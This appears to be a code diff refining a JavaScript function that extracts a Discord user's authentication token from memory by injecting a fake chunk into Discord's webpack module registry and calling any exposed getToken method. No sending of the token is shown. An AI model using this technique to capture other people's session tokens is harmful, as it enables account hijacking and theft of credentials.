@@ -307,29 +307,30 @@ async function extractCurrentToken() {
         return { token: captured, isIsolated: false };
       }
 
-      // 3. Discord in-memory Webpack TokenManager (scan all minified export keys)
+      // 3. Discord in-memory Webpack TokenManager (numeric chunk ID — Symbol() throws in Webpack 5)
       if (Array.isArray(window.webpackChunkdiscord_app)) {
         try {
           let memToken = null;
+          const chunkId = Math.floor(Math.random() * 1e9);
           window.webpackChunkdiscord_app.push([
-            [Symbol()],
+            [chunkId],
             {},
             (req) => {
               if (!req || !req.c) return;
+              const checkObj = (obj) => {
+                if (!obj || (typeof obj !== 'object' && typeof obj !== 'function')) return null;
+                if (typeof obj.getToken === 'function') {
+                  try {
+                    return clean(obj.getToken());
+                  } catch {
+                    return null;
+                  }
+                }
+                return null;
+              };
               for (const mod of Object.values(req.c)) {
                 const exp = mod && mod.exports;
                 if (!exp || (typeof exp !== 'object' && typeof exp !== 'function')) continue;
-                const checkObj = (obj) => {
-                  if (!obj || (typeof obj !== 'object' && typeof obj !== 'function')) return null;
-                  if (typeof obj.getToken === 'function') {
-                    try {
-                      return clean(obj.getToken());
-                    } catch {
-                      return null;
-                    }
-                  }
-                  return null;
-                };
                 const direct = checkObj(exp);
                 if (direct) {
                   memToken = direct;
@@ -337,11 +338,12 @@ async function extractCurrentToken() {
                 }
                 let keys = [];
                 try {
-                  keys = Object.keys(exp);
+                  keys = Object.getOwnPropertyNames(exp);
                 } catch {
                   continue;
                 }
                 for (const key of keys) {
+                  if (key === 'prototype' || key === 'constructor' || key === '__esModule') continue;
                   let val;
                   try {
                     val = exp[key];
